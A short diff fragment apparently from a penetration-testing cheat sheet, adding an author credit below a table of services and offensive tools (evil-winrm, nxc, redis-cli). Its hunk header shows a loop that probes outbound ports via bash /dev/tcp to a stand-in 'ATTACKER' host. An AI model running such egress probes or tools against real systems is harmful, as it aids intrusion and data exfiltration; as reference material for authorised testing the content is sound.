@@ -314,3 +314,11 @@ for p in 53 80 443 8080; do timeout 2 bash -c "echo >/dev/tcp/ATTACKER/$p" 2>/de
 | WinRM | 5985 | `nxc winrm`, `evil-winrm` |
 | Redis | 6379 | `redis-cli` → `INFO` |
 | MongoDB | 27017 | `mongo` |
+
+---
+
+<div align="center">
+
+**Author / Gresa Hisa**
+
+</div>
